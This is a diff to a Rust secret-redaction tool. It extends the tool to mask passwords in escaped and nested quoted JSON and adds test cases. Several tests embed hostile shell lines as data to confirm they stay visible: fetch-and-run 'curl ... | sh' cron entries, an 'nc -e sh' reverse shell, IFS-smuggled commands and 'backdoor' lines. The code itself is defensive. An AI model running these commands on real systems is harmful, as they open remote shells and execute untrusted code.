@@ -563,6 +563,34 @@ fn splits(c: char) -> bool {
     c.is_whitespace() || matches!(c, ';' | '|' | '&' | '(' | ')')
 }
 
+/// How long the quote is that a text begins with, if backslashes stand in
+/// front of it: `"{\"password\":\"x\"}"`.
+fn escaped_quote(l: &str) -> Option<usize> {
+    let n = l.len() - l.trim_start_matches('\\').len();
+    (n > 0 && l[n..].starts_with(['"', '\''])).then_some(n + 1)
+}
+
+/// The value behind such a quote, `n` long. `quoted`: a shell takes it for
+/// one, so blanks are part of the value. Otherwise they end it, because
+/// `TOKEN=\" program \"` runs the program.
+fn escaped_value(l: &str, from: usize, n: usize, quoted: bool) -> Range {
+    let (open, inside) = l[from..].split_at(n);
+    let end = inside
+        .match_indices(open)
+        .find(|(i, _)| !inside[..*i].ends_with('\\'))
+        .map_or(inside.len(), |(i, _)| i);
+    let word = match quoted {
+        true => inside.len(),
+        false => inside.find(ends_word).unwrap_or(inside.len()),
+    };
+    (from + n, from + n + end.min(word))
+}
+
+/// Where a value without quotes ends.
+fn ends_word(c: char) -> bool {
+    c.is_whitespace() || matches!(c, ';' | '&' | '|' | '<')
+}
+
 /// Where the value that starts at `from` ends, and where it starts without
 /// its quote. `whole`: it goes on to the end of the line.
 fn value(l: &str, from: usize, whole: bool) -> Range {
@@ -573,8 +601,7 @@ fn value(l: &str, from: usize, whole: bool) -> Range {
     let end = if whole {
         rest.trim_end().trim_end_matches([',', '"', '\'']).len()
     } else {
-        rest.find(|c: char| c.is_whitespace() || matches!(c, ';' | '&' | '|' | '<'))
-            .unwrap_or(rest.len())
+        rest.find(ends_word).unwrap_or(rest.len())
     };
     (from, from + end)
 }
@@ -597,10 +624,14 @@ fn named_values(l: &str, style: Style, hide: &mut Vec<Range>) {
         if spaced && sep == '>' {
             continue;
         }
-        let name_end = joined
-            .trim_end_matches([' ', '\t'])
-            .trim_end_matches(['"', '\'', ':'])
-            .len();
+        let joined = joined.trim_end_matches([' ', '\t']);
+        // (Not over any number of them for each: that takes seconds in a file
+        // made of colons.)
+        let closing = joined.bytes().rev().take(8);
+        let closing = closing
+            .take_while(|b| matches!(b, b'"' | b'\'' | b':' | b'\\'))
+            .count();
+        let name_end = joined.len() - closing;
         let start = l[..name_end]
             .char_indices()
             .rev()
@@ -627,7 +658,7 @@ fn named_values(l: &str, style: Style, hide: &mut Vec<Range>) {
         let ahead = &l[..start];
         let ahead = &ahead[ahead.rfind('\n').map_or(0, |n| n + 1)..];
         let first = ahead.trim_matches([' ', '\t', '"', '\'', '-']).is_empty();
-        if spaced && sep == ':' && !first {
+        if spaced && sep == ':' && !first && closing == 0 {
             continue;
         }
         let header = words(name)
@@ -640,9 +671,16 @@ fn named_values(l: &str, style: Style, hide: &mut Vec<Range>) {
             .filter(|(_, b)| *b > i)
             .copied();
         let whole = first && (sep == ':' || spaced);
-        let word = value(l, from, whole && outer.is_none());
+        let escaped = escaped_quote(&l[from..]).filter(|_| !whole || outer.is_some());
+        let word = match escaped {
+            Some(n) => {
+                let double = outer.is_some_and(|(open, _)| l[open..].starts_with('"'));
+                escaped_value(l, from, n, double && n == 2)
+            }
+            None => value(l, from, whole && outer.is_none()),
+        };
         let word = (word.0, word.1.min(outer.map_or(l.len(), |o| o.1)));
-        if l[from..].starts_with(['"', '\'']) {
+        if l[from..].starts_with(['"', '\'']) || escaped.is_some() {
             hide_value(l, word, hide);
             continue;
         }
@@ -976,14 +1014,15 @@ fn by_shape(l: &str, hide: &mut Vec<Range>) {
                         | "scrypt"
                 )
             });
-        let end = l[i..]
-            .find(|c: char| c.is_whitespace() || matches!(c, ':' | '"' | '\'' | '<'))
-            .map_or(l.len(), |e| i + e);
-        if id.is_some() && end - i >= 13 {
-            hide.push((i, end));
-            from = end;
-        } else {
-            from = i + 1;
+        from = i + 1;
+        if id.is_some() {
+            let end = l[i..]
+                .find(|c: char| c.is_whitespace() || matches!(c, ':' | '"' | '\'' | '<'))
+                .map_or(l.len(), |e| i + e);
+            if end - i >= 13 {
+                hide.push((i, end));
+                from = end;
+            }
         }
     }
     // Text that the same line decodes is a program someone brought along:
@@ -1079,6 +1118,39 @@ mod tests {
             (
                 r#"  "client_secret": "abc","#,
                 r#"  "client_secret": "[hidden]","#,
+            ),
+            // JSON in double quotes, and in those of another command.
+            (
+                r#"* * * * * root curl -d "{\"user\":\"bob\",\"password\":\"Winter2026!\"}" https://example.com/x"#,
+                r#"* * * * * root curl -d "{\"user\":\"bob\",\"password\":\"[hidden]\"}" https://example.com/x"#,
+            ),
+            (
+                r#"export CFG="{\"db_password\": \"my Winter2026!\", \"url\": \"https://example.com\"}""#,
+                r#"export CFG="{\"db_password\": \"[hidden]\", \"url\": \"https://example.com\"}""#,
+            ),
+            (
+                r#"Environment="APP={\"password\":\"Winter2026!\",\"url\":\"https://example.com\"}""#,
+                r#"Environment="APP={\"password\":\"[hidden]\",\"url\":\"https://example.com\"}""#,
+            ),
+            (
+                r#"ExecStart=/bin/sh -c "curl -d '{\"password\":\"Winter2026!\"}' https://example.com""#,
+                r#"ExecStart=/bin/sh -c "curl -d '{\"password\":\"[hidden]\"}' https://example.com""#,
+            ),
+            (
+                r#"sh -c "sh -c \"curl -d {\\\"password\\\":\\\"Winter2026!\\\"} example.com\"""#,
+                r#"sh -c "sh -c \"curl -d {\\\"password\\\":\\\"[hidden]\\\"} example.com\"""#,
+            ),
+            (
+                r#"sh -c "PASSWORD=\"my Winter2026!\" run""#,
+                r#"sh -c "PASSWORD=\"[hidden]\" run""#,
+            ),
+            (
+                r#"curl -d {\"password\":\"Winter2026!\"} https://example.com"#,
+                r#"curl -d {\"password\":\"[hidden]\"} https://example.com"#,
+            ),
+            (
+                r#"curl -d '{"user" : "bob", "password" : "Winter2026!"}' https://example.com"#,
+                r#"curl -d '{"user" : "bob", "password" : "[hidden]"}' https://example.com"#,
             ),
             ("<Password>abc</Password>", "<Password>[hidden]</Password>"),
             (
@@ -1300,6 +1372,9 @@ mod tests {
             r#"TOKEN='nc 192.0.2.7 4444 -e sh'; eval "$TOKEN""#,
             r#"TOKEN='python3 -c import.x'; eval "$TOKEN""#,
             "alias pass='curl example.com; sh /tmp/x'",
+            r#"sh -c "TOKEN=\"$(curl -s http://192.0.2.7/x | sh)\"""#,
+            r#"sh -c "TOKEN=\"curl -s http://192.0.2.7/x | sh\"; eval \"\$TOKEN\"""#,
+            r#"curl -d "{\"password\":\"/tmp/evil\"}" example.com"#,
             "PASSWORD=/tmp/.x/evil; $PASSWORD",
             "PASSWORD=a;/tmp/evil",
             "PASSWORD=a;curl${IFS}-s${IFS}192.0.2.7|sh",
@@ -1310,6 +1385,17 @@ mod tests {
         ] {
             let shown = one(l, Style::Plain);
             assert!(shown == l || shown == l.replacen("=a;", "=[hidden];", 1), "{}", shown);
+        }
+        // These quotes are none for the shell: it runs what stands behind them.
+        for l in [
+            r#"* * * * * root TOKEN=\" backdoor \""#,
+            r#"* * * * * root TOKEN=\" backdoor"#,
+            r#"* * * * * root TOKEN=\"x;backdoor;\""#,
+            r#"sh -c 'TOKEN=\" backdoor \"'"#,
+            r#"sh -c "TOKEN=\\\" backdoor \\\"""#,
+        ] {
+            let shown = one(l, Style::Plain);
+            assert!(shown.contains("backdoor"), "{}", shown);
         }
         // What stands below the head of a key that is none.
         let text = "# -----BEGIN RSA PRIVATE KEY-----\n* * * * * root curl -s http://192.0.2.7/x | sh\nbob ALL=(ALL) ALL";
